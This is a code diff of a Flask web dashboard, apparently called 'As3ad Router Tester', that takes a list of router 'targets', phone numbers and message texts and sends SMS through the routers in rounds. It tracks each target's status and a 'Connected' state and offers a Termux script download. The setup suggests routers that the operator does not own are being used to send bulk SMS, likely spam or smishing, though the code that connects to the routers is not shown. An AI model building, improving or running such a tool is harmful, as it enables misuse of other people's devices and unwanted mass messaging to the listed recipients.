-      <button class="btn btn-p btn-sm" onclick="selectOnlyUnchecked()">Only Untested</button>
-      <button class="btn btn-s btn-sm" onclick="exportSelected()">⬇ Export Selected</button>
-      <span>Selected: <span class="count" id="selectedCount">0</span> / <span id="totalCount">0</span></span>
+      <button class="btn btn-outline btn-sm" onclick="selectAll(true)">Select All</button>
+      <button class="btn btn-outline btn-sm" onclick="selectAll(false)">Deselect All</button>
+      <button class="btn btn-outline btn-sm" onclick="selectOnlyUnchecked()">Only Untested</button>
+      <button class="btn btn-outline btn-sm" onclick="exportSelected()">Export Selected</button>
+      <span style="margin-left:auto">Selected: <span class="count" id="selectedCount">0</span> / <span id="totalCount">0</span></span>
     </div>
     <div class="targets-list" id="targetsList" style="display:none"></div>
   </div>
@@ -548,103 +416,74 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
     </div>
     <div class="fg">
       <label>Or paste numbers here (one per line)</label>
-      <textarea id="phonesInput" placeholder="+972500000001&#10;+972500000002&#10;+972500000003"></textarea>
+      <textarea id="phonesInput" placeholder="+972500000001&#10;+972500000002" style="min-height:80px"></textarea>
     </div>
-    <button class="btn btn-p" onclick="savePhones()">💾 Save Phones</button>
+    <button class="btn btn-outline" onclick="savePhones()">Save Phones</button>
     <span id="phonesInfo" style="margin-left:12px;font-size:13px;color:var(--muted)"></span>
-    <div class="phones-count">Currently: <b id="phonesCount">0</b> phone number(s)</div>
+    <div style="font-size:13px;color:var(--muted);margin-top:12px">Currently: <b id="phonesCount" style="color:var(--primary)">0</b> phone number(s)</div>
   </div>
 
   <!-- 3. Texts -->
   <div class="card">
     <div class="card-title">3) Message Text File (Optional)</div>
     <div class="fg">
-      <label>Upload .txt file (one text per line) — if provided, texts are used instead of router numbers</label>
+      <label>Upload .txt file (one text per line)</label>
       <input type="file" id="textsFile" accept=".txt" onchange="loadTextsFromFile(this)">
     </div>
     <div class="fg" id="textsPreviewBox" style="display:none">
       <label>Preview — <span id="textsCount">0</span> text(s) loaded</label>
-      <textarea id="textsInput" style="min-height:140px"></textarea>
+      <textarea id="textsInput" style="min-height:100px"></textarea>
     </div>
-    <div style="display:flex;gap:10px;flex-wrap:wrap;margin-top:6px">
-      <button class="btn btn-p" onclick="saveTexts()">💾 Save Texts</button>
-      <button class="btn btn-w" onclick="clearTexts()">🗑 Clear Texts</button>
+    <div style="display:flex;gap:12px;flex-wrap:wrap;margin-top:12px">
+      <button class="btn btn-outline" onclick="saveTexts()">Save Texts</button>
+      <button class="btn btn-outline" onclick="clearTexts()">Clear Texts</button>
       <span id="textsInfo" style="font-size:13px;color:var(--muted);align-self:center"></span>
     </div>
   </div>
 
   <!-- 4. Settings -->
   <div class="card">
-    <div class="card-title">4) Marathon Sending Settings (For Weak Routers)</div>
+    <div class="card-title">4) Sequential Round-Robin Settings</div>
     
-    <!-- New Toggle for Distribution -->
-    <div class="toggle-box">
-      <input type="checkbox" id="distributePhones" checked>
-      <label for="distributePhones">
-        <b>Distribute phones equally among selected routers (Load Balancing)</b>
-        <div class="desc">If checked: Each router will send to a subset of the numbers (e.g., 3 routers + 120 numbers = 40 per router).<br>If unchecked: Every router will send to ALL numbers.</div>
-      </label>
-    </div>
-
     <div class="row">
       <div class="fg">
-        <label>Messages per router</label>
-        <input type="number" id="msgPerIp" value="1" min="1" max="20">
+        <label>Number of Rounds (Messages per router)</label>
+        <input type="number" id="rounds" value="10" min="1" max="1000">
       </div>
       <div class="fg">
-        <label>Workers (Use 1 or 2 for stability)</label>
-        <input type="number" id="workers" value="1" min="1" max="4">
+        <label>Delay between routers (seconds)</label>
+        <input type="number" id="delayBetweenRouters" value="5" min="1" max="60">
       </div>
     </div>
     <div class="row">
       <div class="fg">
-        <label>Phones per batch (Keep it small: 3-5)</label>
-        <input type="number" id="phonesPerBatch" value="4" min="1" max="10">
-      </div>
-      <div class="fg">
-        <label>Delay between batches (min-max sec)</label>
-        <div style="display:flex;gap:8px">
-          <input type="number" id="batchDelayMin" value="30" min="10" max="300" placeholder="min sec">
-          <input type="number" id="batchDelayMax" value="45" min="15" max="300" placeholder="max sec">
-        </div>
-      </div>
-    </div>
-    <div class="row" style="border-top: 1px solid #1e293b; padding-top: 14px; margin-top: 14px;">
-      <div class="fg">
-        <label>Deep Sleep every X batches (0 to disable)</label>
-        <input type="number" id="deepSleepAfter" value="5" min="0" max="20">
-      </div>
-      <div class="fg">
-        <label>Deep Sleep duration (min-max sec)</label>
-        <div style="display:flex;gap:8px">
-          <input type="number" id="deepSleepMin" value="180" min="30" max="600" placeholder="min sec">
-          <input type="number" id="deepSleepMax" value="240" min="60" max="600" placeholder="max sec">
-        </div>
+        <label>Delay between rounds (seconds)</label>
+        <input type="number" id="delayBetweenRounds" value="10" min="1" max="300">
       </div>
     </div>
     
     <div class="batch-hint">
-      <b>ℹ Marathon Mode Active:</b> This strategy adds random delays, handles timeouts gently, and puts routers to "Deep Sleep" periodically to prevent crashes when sending to many numbers.
+      <b>How it works:</b> Router 1 sends 1 SMS, then Router 2 sends 1 SMS... until all routers finish. Then they wait for the "Delay between rounds". This gives each router a long rest while the others are working, preventing any hangs. It also cycles through phone numbers sequentially.
     </div>
   </div>
 
   <!-- 5. Controls -->
   <div class="card">
-    <div class="card-title">5) Controls</div>
+    <div class="card-title">5) Job Controls</div>
     <div class="btns">
-      <button class="btn btn-s" id="btnStart" onclick="startJob()">▶ Start / Resume</button>
+      <button class="btn btn-p" id="btnStart" onclick="startJob()">▶ Start / Resume</button>
       <button class="btn btn-d" id="btnStop" onclick="stopJob()" disabled>⏹ Stop</button>
       <button class="btn btn-w" onclick="resetProgress()">↺ Reset Progress</button>
-      <button class="btn btn-p" onclick="downloadTermux()">⬇ Download Termux Script</button>
-      <button class="btn btn-p" onclick="downloadSuccess()">⬇ Download Success Results</button>
-      <button class="btn btn-p" onclick="window.location.href='/logs'">📋 Open Operations Log</button>
+      <button class="btn btn-outline" onclick="downloadTermux()">⬇ Download Termux Script</button>
+      <button class="btn btn-outline" onclick="downloadSuccess()">⬇ Download Results</button>
+      <button class="btn btn-outline" onclick="window.location.href='/logs'">View Logs</button>
     </div>
   </div>
 </div>
 
 <script>
 let allTargets = [];
-let checkedTargets = new Set();
+let checkedTargets = new Map();
 
 async function saveTargets(){
   const file = document.getElementById('targetsFile').files[0];
@@ -663,8 +502,15 @@ async function loadTargetsList(){
   const r = await fetch('/api/targets');
   const d = await r.json();
   allTargets = d.targets || [];
-  checkedTargets = new Set(d.checked || []);
+  checkedTargets = new Map(Object.entries(d.checked || {}));
   renderTargetsList();
+}
+
+function getStatusBadge(status) {
+  if(!status) return `<span class="status-badge sb-none">Untested</span>`;
+  if(status.includes('SENT')) return `<span class="status-badge sb-ok">${status}</span>`;
+  if(status.includes('FAIL') || status.includes('TIMEOUT')) return `<span class="status-badge sb-fail">${status}</span>`;
+  return `<span class="status-badge sb-warn">${status}</span>`;
 }
 
 function renderTargetsList(){
@@ -678,11 +524,13 @@ function renderTargetsList(){
   listEl.style.display = 'block';
   toolbar.style.display = 'flex';
   listEl.innerHTML = allTargets.map((t, i) => {
-    const isChecked = !checkedTargets.has(t);
+    const status = checkedTargets.get(t);
+    const isChecked = !status; 
     return `<label class="target-item">
       <input type="checkbox" class="target-cb" data-target="${t}" ${isChecked ? 'checked' : ''} onchange="updateSelectedCount()">
       <span class="seq">${i+1}.</span>
-      <span>${t}</span>
+      <span class="address">${t}</span>
+      ${getStatusBadge(status)}
     </label>`;
   }).join('');
   document.getElementById('totalCount').innerText = allTargets.length;
@@ -708,53 +556,36 @@ function selectOnlyUnchecked(){
 }
 
 function exportSelected(){
-  const selected = Array.from(document.querySelectorAll('.target-cb:checked'))
-    .map(cb => cb.getAttribute('data-target'));
+  const selected = Array.from(document.querySelectorAll('.target-cb:checked')).map(cb => cb.getAttribute('data-target'));
   if(!selected.length){ alert('No targets selected'); return; }
-  const content = selected.join('\\n') + '\\n';
-  const blob = new Blob([content], {type: 'text/plain;charset=utf-8'});
-  const url = URL.createObjectURL(blob);
-  const stamp = new Date().toISOString().slice(0,10);
+  const blob = new Blob([selected.join('\n') + '\n'], {type: 'text/plain;charset=utf-8'});
   const a = document.createElement('a');
-  a.href = url;
-  a.download = 'selected_targets_' + stamp + '.txt';
-  document.body.appendChild(a);
+  a.href = URL.createObjectURL(blob);
+  a.download = 'selected_targets_' + new Date().toISOString().slice(0,10) + '.txt';
   a.click();
-  document.body.removeChild(a);
-  URL.revokeObjectURL(url);
 }
 
 function loadPhonesFromFile(input){
-  const f = input.files[0];
-  if(!f) return;
+  const f = input.files[0]; if(!f) return;
   const reader = new FileReader();
-  reader.onload = (e) => {
-    document.getElementById('phonesInput').value = e.target.result;
-    updatePhonesCount();
-  };
+  reader.onload = (e) => { document.getElementById('phonesInput').value = e.target.result; updatePhonesCount(); };
   reader.readAsText(f);
 }
 
 function updatePhonesCount(){
-  const lines = document.getElementById('phonesInput').value
-    .split('\\n').map(s => s.trim()).filter(Boolean);
-  document.getElementById('phonesCount').innerText = lines.length;
+  const n = document.getElementById('phonesInput').value.split('\n').map(s => s.trim()).filter(Boolean).length;
+  document.getElementById('phonesCount').innerText = n;
 }
 
 async function loadPhones(){
-  const r = await fetch('/api/phones');
-  const d = await r.json();
-  document.getElementById('phonesInput').value = (d.phones || []).join('\\n');
+  const r = await fetch('/api/phones'); const d = await r.json();
+  document.getElementById('phonesInput').value = (d.phones || []).join('\n');
   updatePhonesCount();
 }
 
 async function savePhones(){
-  const phones = getPhonesList();
-  const r = await fetch('/api/save-phones', {
-    method:'POST',
-    headers:{'Content-Type':'application/json'},
-    body: JSON.stringify({phones})
-  });
+  const phones = document.getElementById('phonesInput').value.split('\n').map(s => s.trim()).filter(Boolean);
+  const r = await fetch('/api/save-phones', {method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({phones})});
   const d = await r.json();
   document.getElementById('phonesInfo').innerText = d.message || '';
   updatePhonesCount();
@@ -762,14 +593,8 @@ async function savePhones(){
 
 document.getElementById('phonesInput').addEventListener('input', updatePhonesCount);
 
-function getPhonesList(){
-  return document.getElementById('phonesInput').value
-    .split('\\n').map(s => s.trim()).filter(Boolean);
-}
-
 function loadTextsFromFile(input){
-  const f = input.files[0];
-  if(!f) return;
+  const f = input.files[0]; if(!f) return;
   const reader = new FileReader();
   reader.onload = (e) => {
     document.getElementById('textsInput').value = e.target.result;
@@ -780,69 +605,52 @@ function loadTextsFromFile(input){
 }
 
 function updateTextsCount(){
-  const n = document.getElementById('textsInput').value
-    .split('\\n').map(s => s.trim()).filter(Boolean).length;
+  const n = document.getElementById('textsInput').value.split('\n').map(s => s.trim()).filter(Boolean).length;
   document.getElementById('textsCount').innerText = n;
 }
 
 document.getElementById('textsInput')?.addEventListener('input', updateTextsCount);
 
 async function loadTexts(){
-  const r = await fetch('/api/texts');
-  const d = await r.json();
+  const r = await fetch('/api/texts'); const d = await r.json();
   const texts = d.texts || [];
   if(texts.length){
-    document.getElementById('textsInput').value = texts.join('\\n');
+    document.getElementById('textsInput').value = texts.join('\n');
     document.getElementById('textsPreviewBox').style.display = 'block';
   }
   document.getElementById('textsCount').innerText = texts.length;
 }
 
 async function saveTexts(){
-  const texts = document.getElementById('textsInput').value
-    .split('\\n').map(s => s.trim()).filter(Boolean);
-  const r = await fetch('/api/save-texts', {
-    method:'POST',
-    headers:{'Content-Type':'application/json'},
-    body: JSON.stringify({texts})
-  });
+  const texts = document.getElementById('textsInput').value.split('\n').map(s => s.trim()).filter(Boolean);
+  const r = await fetch('/api/save-texts', {method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({texts})});
   const d = await r.json();
   document.getElementById('textsInfo').innerText = d.message || '';
 }
 
 async function clearTexts(){
-  if(!confirm('Clear all saved texts? Numbers will be used again.')) return;
+  if(!confirm('Clear all saved texts?')) return;
   await fetch('/api/clear-texts', {method:'POST'});
   document.getElementById('textsInput').value = '';
   document.getElementById('textsPreviewBox').style.display = 'none';
-  document.getElementById('textsInfo').innerText = 'Texts cleared — number mode active';
+  document.getElementById('textsInfo').innerText = 'Texts cleared';
 }
 
 async function startJob(){
-  const phones = getPhonesList();
-  if(!phones.length){ alert('Please add at least one phone number'); return; }
-
-  const selected = Array.from(document.querySelectorAll('.target-cb:checked'))
-    .map(cb => cb.getAttribute('data-target'));
-  if(!selected.length){ alert('Please select at least one target'); return; }
+  const phones = document.getElementById('phonesInput').value.split('\n').map(s => s.trim()).filter(Boolean);
+  if(!phones.length){ alert('Add at least one phone number'); return; }
+  const selected = Array.from(document.querySelectorAll('.target-cb:checked')).map(cb => cb.getAttribute('data-target'));
+  if(!selected.length){ alert('Select at least one target'); return; }
 
   const body = {
     phones,
-    messages_per_ip: parseInt(document.getElementById('msgPerIp').value)||1,
-    workers: parseInt(document.getElementById('workers').value)||1,
-    delay_min: 10, delay_max: 20,
-    phones_per_batch: parseInt(document.getElementById('phonesPerBatch').value)||4,
-    batch_delay_min: parseInt(document.getElementById('batchDelayMin').value)||30,
-    batch_delay_max: parseInt(document.getElementById('batchDelayMax').value)||45,
-    deep_sleep_after: parseInt(document.getElementById('deepSleepAfter').value)||0,
-    deep_sleep_min: parseInt(document.getElementById('deepSleepMin').value)||180,
-    deep_sleep_max: parseInt(document.getElementById('deepSleepMax').value)||240,
-    distribute_phones: document.getElementById('distributePhones').checked,
+    rounds: parseInt(document.getElementById('rounds').value)||1,
+    delay_between_routers: parseInt(document.getElementById('delayBetweenRouters').value)||5,
+    delay_between_rounds: parseInt(document.getElementById('delayBetweenRounds').value)||10,
     selected_targets: selected
   };
   const r = await fetch('/api/start', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify(body)});
-  const d = await r.json();
-  if(!r.ok){ alert(d.error||'Error'); return; }
+  if(!r.ok){ const d = await r.json(); alert(d.error||'Error'); return; }
   document.getElementById('btnStart').disabled = true;
   document.getElementById('btnStop').disabled = false;
   pollStatus();
@@ -855,7 +663,7 @@ async function stopJob(){
 }
 
 async function resetProgress(){
-  if(!confirm('Reset all progress? This will clear checked/success files (logs are kept).')) return;
+  if(!confirm('Reset all progress?')) return;
   await fetch('/api/reset', {method:'POST'});
   await loadTargetsList();
   refreshStatus();
@@ -865,20 +673,18 @@ function downloadTermux(){ window.location.href = '/api/termux-script'; }
 function downloadSuccess(){ window.location.href = '/api/download-success'; }
 
 async function refreshStatus(){
-  const r = await fetch('/api/status');
-  const d = await r.json();
+  const r = await fetch('/api/status'); const d = await r.json();
   document.getElementById('sTotal').innerText = d.total || 0;
   document.getElementById('sDone').innerText = d.done || 0;
   document.getElementById('sSuccess').innerText = d.success || 0;
   document.getElementById('sFailed').innerText = d.failed || 0;
-  const pct = d.total ? Math.round((d.done / d.total)*100) : 0;
-  document.getElementById('prog').style.width = pct + '%';
+  document.getElementById('prog').style.width = (d.total ? Math.round((d.done / d.total)*100) : 0) + '%';
+  
   let line = d.running ? '🟡 Running' : '⚪ Idle';
   if(d.current_target) line += ' | ' + d.current_target;
   if(d.started_at) line += ' | Started: ' + d.started_at;
-  if(d.mode) line += ' | Mode: ' + d.mode;
-  if(d.distribute_phones) line += ' | Load Balancing: ON';
   document.getElementById('statusLine').innerText = line;
+  
   document.getElementById('btnStart').disabled = !!d.running;
   document.getElementById('btnStop').disabled = !d.running;
 }
@@ -889,8 +695,7 @@ function pollStatus(){
   if(pollTimer) clearInterval(pollTimer);
   pollTimer = setInterval(async ()=>{
     await refreshStatus();
-    const r = await fetch('/api/status');
-    const d = await r.json();
+    const r = await fetch('/api/status'); const d = await r.json();
     if(!d.running){
       clearInterval(pollTimer);
       document.getElementById('btnStart').disabled = false;
@@ -900,10 +705,7 @@ function pollStatus(){
   }, 3000);
 }
 
-loadTargetsList();
-loadPhones();
-loadTexts();
-refreshStatus();
+loadTargetsList(); loadPhones(); loadTexts(); refreshStatus();
 </script>
 </body>
 </html>
@@ -915,55 +717,57 @@ LOGS_HTML = """
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>As3ad | Operations Log</title>
-<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;900&display=swap" rel="stylesheet">
+<title>As3ad Admin | Operations Log</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
 <style>
-:root{--bg:#050810;--panel:#0f172a;--primary:#00f0ff;--success:#10b981;--danger:#f43f5e;--warning:#f59e0b;--text:#e2e8f0;--muted:#64748b;--border:#1e293b}
-*{box-sizing:border-box;margin:0;padding:0;font-family:'Cairo',sans-serif}
+:root{--bg:#f8fafc;--card:#ffffff;--primary:#2563eb;--text:#1e293b;--muted:#64748b;--border:#e2e8f0;--success:#10b981;--danger:#ef4444}
+*{box-sizing:border-box;margin:0;padding:0;font-family:'Inter',sans-serif}
 body{background:var(--bg);color:var(--text);min-height:100vh}
-.top{background:var(--panel);border-bottom:1px solid var(--border);padding:16px 24px;display:flex;justify-content:space-between;align-items:center}
-.brand{font-size:22px;font-weight:900;display:flex;align-items:center;gap:8px}
-.brand span{color:var(--primary);filter:drop-shadow(0 0 6px var(--primary))}
-.nav-links{display:flex;gap:18px;align-items:center}
-.nav-links a{text-decoration:none;font-weight:700;font-size:14px}
-.nav-links .home-link{color:var(--primary)}
-.nav-links .logout{color:var(--danger)}
-.wrap{max-width:960px;margin:0 auto;padding:28px 18px}
-h1{font-size:24px;font-weight:900;margin-bottom:18px}
-.info{background:rgba(0,240,255,.05);border:1px solid rgba(0,240,255,.18);border-radius:10px;padding:14px;font-size:13px;line-height:1.7;margin-bottom:16px}
-.btn{padding:12px 16px;border:none;border-radius:10px;font-weight:800;cursor:pointer;font-size:13px;display:inline-flex;align-items:center;gap:6px}
-.btn-p{background:var(--primary);color:#000}
-.btn-w{background:var(--warning);color:#000}
+.top{background:var(--card);border-bottom:1px solid var(--border);padding:0 24px;height:64px;display:flex;justify-content:space-between;align-items:center;position:sticky;top:0;z-index:100}
+.brand{font-size:18px;font-weight:700;color:var(--primary)}
+.nav-links{display:flex;gap:24px;align-items:center}
+.nav-links a{text-decoration:none;font-weight:500;font-size:14px;color:var(--muted);transition:color .2s}
+.nav-links a:hover{color:var(--primary)}
+.nav-links a.active{color:var(--primary);font-weight:600}
+.wrap{max-width:1100px;margin:0 auto;padding:32px 24px}
+h1{font-size:24px;font-weight:700;margin-bottom:24px}
+.info{background:#eff6ff;border:1px solid #bfdbfe;color:#1e40af;border-radius:8px;padding:16px;font-size:14px;margin-bottom:24px;line-height:1.5}
+.btn{padding:10px 16px;border:none;border-radius:8px;font-weight:600;font-size:14px;cursor:pointer;display:inline-flex;align-items:center;gap:6px}
+.btn-p{background:var(--primary);color:#fff}
 .btn-d{background:var(--danger);color:#fff}
-.btns{display:flex;flex-wrap:wrap;gap:10px;margin-bottom:18px}
-.log-item{background:var(--panel);border:1px solid var(--border);border-radius:12px;padding:14px 18px;margin-bottom:10px;display:flex;align-items:center;justify-content:space-between;flex-wrap:wrap;gap:12px}
-.log-item .seq{color:var(--primary);font-weight:900;font-size:15px;min-width:48px}
-.log-item .target{font-family:monospace;font-size:14px;color:#cbd5e1;flex:1}
-.log-item .ts{color:var(--muted);font-size:12px;font-family:monospace}
-.badge{display:inline-block;padding:4px 12px;border-radius:20px;font-size:12px;font-weight:900}
-.badge-ok{background:rgba(16,185,129,.15);color:var(--success);border:1px solid rgba(16,185,129,.35)}
-.badge-partial{background:rgba(245,158,11,.15);color:var(--warning);border:1px solid rgba(245,158,11,.35)}
-.badge-fail{background:rgba(244,63,94,.15);color:var(--danger);border:1px solid rgba(244,63,94,.35)}
-.badge-connect{background:rgba(0,240,255,.15);color:var(--primary);border:1px solid rgba(0,240,255,.35)}
+.btn-outline{background:#fff;border:1px solid var(--border);color:var(--text)}
+.btn-outline:hover{background:var(--bg)}
+.btns{display:flex;flex-wrap:wrap;gap:12px;margin-bottom:24px}
+.log-item{background:var(--card);border:1px solid var(--border);border-radius:10px;padding:16px 20px;margin-bottom:12px;display:flex;align-items:center;justify-content:space-between;flex-wrap:wrap;gap:16px}
+.log-item .seq{color:var(--muted);font-weight:600;font-size:14px;min-width:40px}
+.log-item .target{font-family:monospace;font-size:14px;color:var(--text);flex:1;font-weight:500}
+.log-item .ts{color:var(--muted);font-size:12px}
+.badge{display:inline-block;padding:4px 12px;border-radius:20px;font-size:12px;font-weight:600}
+.badge-ok{background:#d1fae5;color:#065f46}
+.badge-fail{background:#fee2e2;color:#991b1b}
+.badge-partial{background:#fef3c7;color:#92400e}
+.badge-connect{background:#e0f2fe;color:#0369a1}
 .empty{text-align:center;padding:40px;color:var(--muted);font-size:14px}
+@media(max-width:768px){.top{padding:0 16px}.wrap{padding:20px 16px}}
 </style>
 </head>
 <body>
 <div class="top">
-  <div class="brand"><span>⚡</span> As3ad Router Tester</div>
+  <div class="brand">As3ad Admin</div>
   <div class="nav-links">
-    <a href="/" class="home-link">← Back to Dashboard</a>
-    <a href="/logout" class="logout">Logout</a>
+    <a href="/">Dashboard</a>
+    <a href="/logs" class="active">Operations Log</a>
+    <a href="/logout" style="color:var(--danger)">Logout</a>
   </div>
 </div>
 
 <div class="wrap">
-  <h1>📋 Operations Log (Summary)</h1>
+  <h1>Operations Log</h1>
   
   <div class="btns">
-    <button class="btn btn-p" onclick="loadLogs()">🔄 Refresh</button>
-    <button class="btn btn-p" onclick="exportLogs()">⬇ Export Logs</button>
-    <button class="btn btn-d" onclick="clearLogs()">🗑 Clear Logs</button>
+    <button class="btn btn-outline" onclick="loadLogs()">Refresh</button>
+    <button class="btn btn-outline" onclick="exportLogs()">Export Logs</button>
+    <button class="btn btn-d" onclick="clearLogs()">Clear Logs</button>
   </div>
 
   <div class="info" id="logsInfo">Loading...</div>
@@ -972,19 +776,14 @@ h1{font-size:24px;font-weight:900;margin-bottom:18px}
 
 <script>
 async function loadLogs(){
-  const r = await fetch('/api/logs');
-  const d = await r.json();
+  const r = await fetch('/api/logs'); const d = await r.json();
   const logs = d.logs || [];
-
   const totalTargets = logs.length;
   const totalSent = logs.reduce((sum, l) => sum + (l.total_sent || 0), 0);
   const totalOk = logs.reduce((sum, l) => sum + (l.total_ok || 0), 0);
 
   document.getElementById('logsInfo').innerHTML =
-    `<b>Routers Processed:</b> ${totalTargets} | ` +
-    `<b>Total SMS Sent:</b> ${totalSent} | ` +
-    `<b style="color:var(--success)">✅ OK:</b> ${totalOk} | ` +
-    `<b style="color:var(--danger)">❌ Failed:</b> ${totalSent - totalOk}`;
+    `<b>Routers Processed:</b> ${totalTargets} | <b>Total SMS:</b> ${totalSent} | <b style="color:var(--success)">OK:</b> ${totalOk} | <b style="color:var(--danger)">Failed:</b> ${totalSent - totalOk}`;
 
   const container = document.getElementById('logsContainer');
   if(!logs.length){
@@ -997,13 +796,11 @@ async function loadLogs(){
     if(log.total_ok === 0) badgeClass = 'badge-fail';
     else if(log.total_ok < log.total_sent) badgeClass = 'badge-partial';
 
-    const batchStr = log.total_batches > 1 ? `(Batch ${log.batches_completed}/${log.total_batches})` : '';
-
     return `<div class="log-item">
       <span class="seq">#${log.seq}</span>
       <span class="target">${log.target}</span>
-      <span class="badge badge-connect">🔗 Connected</span>
-      <span class="badge ${badgeClass}">SMS: ${log.total_ok}/${log.total_sent} ${batchStr}</span>
+      <span class="badge badge-connect">Connected</span>
+      <span class="badge ${badgeClass}">SMS: ${log.total_ok}/${log.total_sent}</span>
       <span class="ts">${log.ts}</span>
     </div>`;
   }).join('');
@@ -1017,8 +814,7 @@ async function clearLogs(){
 
 function exportLogs(){ window.location.href = '/api/export-logs'; }
 
-setInterval(loadLogs, 3000);
-loadLogs();
+setInterval(loadLogs, 3000); loadLogs();
 </script>
 </body>
 </html>
@@ -1027,14 +823,12 @@ loadLogs();
 # ====================== Routes ======================
 @app.route("/")
 def index():
-    if not session.get("logged_in"):
-        return redirect(url_for("login"))
+    if not session.get("logged_in"): return redirect(url_for("login"))
     return render_template_string(DASHBOARD_HTML)
 
 @app.route("/logs")
 def logs_page():
-    if not session.get("logged_in"):
-        return redirect(url_for("login"))
+    if not session.get("logged_in"): return redirect(url_for("login"))
     return render_template_string(LOGS_HTML)
 
 @app.route("/login", methods=["GET", "POST"])
@@ -1061,77 +855,57 @@ def api_save_targets():
         content = f.read().decode("utf-8", errors="ignore")
         lines.extend([l.strip() for l in content.splitlines() if l.strip()])
     paste = request.form.get("paste", "")
-    if paste:
-        lines.extend([l.strip() for l in paste.splitlines() if l.strip()])
-    cleaned = []
-    for l in lines:
-        n = normalize_target(l)
-        if n: cleaned.append(n)
+    if paste: lines.extend([l.strip() for l in paste.splitlines() if l.strip()])
+    cleaned = [normalize_target(l) for l in lines if normalize_target(l)]
     cleaned = list(dict.fromkeys(cleaned))
-    with open(TARGETS_FILE, "w", encoding="utf-8") as fh:
-        fh.write("\n".join(cleaned) + "\n")
+    with open(TARGETS_FILE, "w", encoding="utf-8") as fh: fh.write("\n".join(cleaned) + "\n")
     return jsonify({"message": f"Saved {len(cleaned)} targets", "count": len(cleaned)})
 
 @app.route("/api/targets")
 def api_targets():
     targets = load_lines(TARGETS_FILE)
-    return jsonify({"targets": targets, "checked": list(load_checked())})
+    return jsonify({"targets": targets, "checked": load_checked()})
 
 # ---------- Phones ----------
 @app.route("/api/phones")
-def api_phones():
-    return jsonify({"phones": load_lines(PHONES_FILE)})
+def api_phones(): return jsonify({"phones": load_lines(PHONES_FILE)})
 
 @app.route("/api/save-phones", methods=["POST"])
 def api_save_phones():
     data = request.json or {}
-    phones = data.get("phones", []) or []
-    cleaned = [normalize_phone(p) for p in phones]
-    cleaned = [p for p in cleaned if p]
+    cleaned = [normalize_phone(p) for p in data.get("phones", []) if normalize_phone(p)]
     cleaned = list(dict.fromkeys(cleaned))
-    with open(PHONES_FILE, "w", encoding="utf-8") as fh:
-        fh.write("\n".join(cleaned) + "\n")
+    with open(PHONES_FILE, "w", encoding="utf-8") as fh: fh.write("\n".join(cleaned) + "\n")
     return jsonify({"message": f"Saved {len(cleaned)} phone(s)", "count": len(cleaned)})
 
 # ---------- Texts ----------
 @app.route("/api/texts")
-def api_texts():
-    return jsonify({"texts": load_lines(TEXTS_FILE)})
+def api_texts(): return jsonify({"texts": load_lines(TEXTS_FILE)})
 
 @app.route("/api/save-texts", methods=["POST"])
 def api_save_texts():
     data = request.json or {}
-    texts = data.get("texts", []) or []
-    cleaned = [t.strip() for t in texts if t and t.strip()]
-    with open(TEXTS_FILE, "w", encoding="utf-8") as fh:
-        fh.write("\n".join(cleaned) + "\n")
+    cleaned = [t.strip() for t in data.get("texts", []) if t and t.strip()]
+    with open(TEXTS_FILE, "w", encoding="utf-8") as fh: fh.write("\n".join(cleaned) + "\n")
     return jsonify({"message": f"Saved {len(cleaned)} text(s)", "count": len(cleaned)})
 
 @app.route("/api/clear-texts", methods=["POST"])
 def api_clear_texts():
-    if os.path.exists(TEXTS_FILE):
-        os.remove(TEXTS_FILE)
+    if os.path.exists(TEXTS_FILE): os.remove(TEXTS_FILE)
     return jsonify({"status": "cleared"})
 
 # ---------- Logs ----------
 @app.route("/api/logs")
 def api_logs():
-    ops = load_operations()
-    grouped = {}
+    ops = load_operations(); grouped = {}
     for op in ops:
         target = op.get("target")
         if not target: continue
         if target not in grouped:
-            grouped[target] = {
-                "target": target, "seq": op.get("seq"), "mode": op.get("mode"), "ts": op.get("ts"),
-                "total_sent": 0, "total_ok": 0, "batches_completed": 0, "total_batches": op.get("total_batches", 1)
-            }
+            grouped[target] = {"target": target, "seq": op.get("seq"), "mode": op.get("mode"), "ts": op.get("ts"), "total_sent": 0, "total_ok": 0}
         grouped[target]["ts"] = op.get("ts")
-        grouped[target]["total_batches"] = max(grouped[target]["total_batches"], op.get("total_batches", 1))
-        results = op.get("results", [])
-        grouped[target]["total_sent"] += len(results)
-        grouped[target]["total_ok"] += sum(1 for r in results if r["ok"])
-        if "batch" in op: grouped[target]["batches_completed"] += 1
+        grouped[target]["total_sent"] += 1
+        if op.get("ok"): grouped[target]["total_ok"] += 1
     result = list(grouped.values())
     result.sort(key=lambda x: x["ts"] or "", reverse=True)
     return jsonify({"logs": result})
@@ -1150,35 +924,22 @@ def api_export_logs():
 # ---------- Job ----------
 @app.route("/api/start", methods=["POST"])
 def api_start():
-    if current_job.get("running"):
-        return jsonify({"error": "A job is already running"}), 400
+    if current_job.get("running"): return jsonify({"error": "A job is already running"}), 400
     data = request.json or {}
-
-    raw_phones = data.get("phones", [])
-    phones = [normalize_phone(p) for p in raw_phones if normalize_phone(p)]
+    phones = [normalize_phone(p) for p in data.get("phones", []) if normalize_phone(p)]
     phones = list(dict.fromkeys(phones))
     if not phones: return jsonify({"error": "Phone numbers required"}), 400
     with open(PHONES_FILE, "w", encoding="utf-8") as fh: fh.write("\n".join(phones) + "\n")
+    if not os.path.exists(TARGETS_FILE) or not load_lines(TARGETS_FILE): return jsonify({"error": "No targets found."}), 400
 
-    if not os.path.exists(TARGETS_FILE) or not load_lines(TARGETS_FILE):
-        return jsonify({"error": "No targets found."}), 400
-
-    messages_per_ip = max(1, min(20, int(data.get("messages_per_ip", 1))))
-    workers = max(1, min(4, int(data.get("workers", 1))))
-    phones_per_batch = max(1, min(10, int(data.get("phones_per_batch", 4))))
-    batch_delay_min = max(10, int(data.get("batch_delay_min", 30)))
-    batch_delay_max = max(batch_delay_min + 5, int(data.get("batch_delay_max", 45)))
-    deep_sleep_after = max(0, int(data.get("deep_sleep_after", 0)))
-    deep_sleep_min = max(30, int(data.get("deep_sleep_min", 180)))
-    deep_sleep_max = max(deep_sleep_min + 30, int(data.get("deep_sleep_max", 240)))
-    distribute_phones = bool(data.get("distribute_phones", True))
